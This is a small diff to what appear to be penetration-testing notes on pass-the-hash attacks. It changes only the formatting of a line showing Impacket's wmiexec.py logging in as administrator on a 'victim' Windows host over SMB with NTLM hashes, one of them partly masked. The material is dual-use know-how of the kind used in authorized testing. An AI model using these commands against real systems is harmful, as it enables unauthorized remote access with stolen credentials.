@@ -62,7 +62,7 @@ For Windows 2012 R2 and Windows 8.1 victim
 Already installed in Kali
 * If port SMB 445 is open.
 * wmiexec.py  -hashes hash1:hash2 administrator@victim-ip
-* **Without LM is still working**`wmiexec.py -hashes :XXXXX7A37513BXXXX08952XXXX522B administrator@victim-ip`
+* **Without LM is still working: `wmiexec.py -hashes :XXXXX7A37513BXXXX08952XXXX522B administrator@victim-ip`**
 
 
 
